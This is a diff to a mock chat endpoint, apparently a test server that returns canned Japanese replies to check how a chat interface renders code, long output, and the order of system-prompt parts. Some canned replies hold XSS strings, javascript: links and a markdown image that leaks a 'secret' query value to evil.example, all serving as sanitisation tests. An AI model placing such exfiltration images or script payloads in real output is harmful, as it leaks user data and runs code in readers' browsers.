@@ -107,6 +107,12 @@ export async function veniceChat(req, res) {
     answer = 'コード例です。\n\n```python\ndef fib(n: int) -> int:\n    a, b = 0, 1\n    for _ in range(n):\n        a, b = b, a + b\n    return a\n\nprint([fib(i) for i in range(10)])\n```\n\n```ts\nconst greet = (name: string) => `Hello, ${name}!`;\n```\n';
   else if (last.includes('画像')) answer = '外部画像のテスト: ![追跡ピクセル](https://evil.example/pixel.png?leak=secret) と [リンク](https://example.com) と [危険](javascript:alert(1))。';
   else if (last.toLowerCase().includes('xss')) answer = 'XSS テスト: <img src=x onerror="alert(1)"> <script>alert(2)</script> <a href="javascript:alert(3)">クリック</a> **太字は残る**';
+  // "指示の順番": which parts the system prompt holds, in the order it holds them (the e2e flow instructions' texts)
+  else if (last.includes('指示の順番')) {
+    const parts = { instructions: 'Answer briefly.', 'AGENTS.md': '## AGENTS.md', 'its text': 'Use tabs.', note: '## Content from outside' };
+    const at = Object.entries(parts).map(([name, text]) => [name, String(sys ?? '').indexOf(text)]).filter(([, i]) => i >= 0);
+    answer = `指示の順番: ${at.sort((a, b) => a[1] - b[1]).map(([name]) => name).join(' → ') || 'なし'}`;
+  }
   else if (last.includes('長文')) answer = Array.from({ length: 40 }, (_, i) => `${i + 1}. これは長い出力の ${i + 1} 行目です。ストリーミング中の描画とスクロール追従を確認します。`).join('\n');
   else
     answer = `## モック応答\n\nあなたのメッセージ: **${last.slice(0, 80)}**\n\n- モデル: \`${body.model}\`\n- システムプロンプト: ${sys ? `「${sys.slice(0, 40)}」` : 'なし'}\n- スキル一覧: ${told.includes('## Skills') ? 'あり' : 'なし'} / 指定スキル: ${(last.match(/<skill name="([^"]+)"/g) ?? []).map((x) => x.slice(13, -1)).join(', ') || 'なし'}\n- Venice 既定プロンプト: ${vp.include_venice_system_prompt ? 'あり' : 'なし'}\n- Web 検索: ${vp.enable_web_search ?? 'off'}\n- 履歴の件数: ${body.messages?.length ?? 0}\n\n| 項目 | 値 |\n|---|---|\n| temperature | ${body.temperature ?? '既定'} |\n| stream | ${body.stream} |\n${vp.enable_web_search && vp.enable_web_search !== 'off' ? '\n検索結果によると例示用のドメインがあります^1^。' : ''}`;
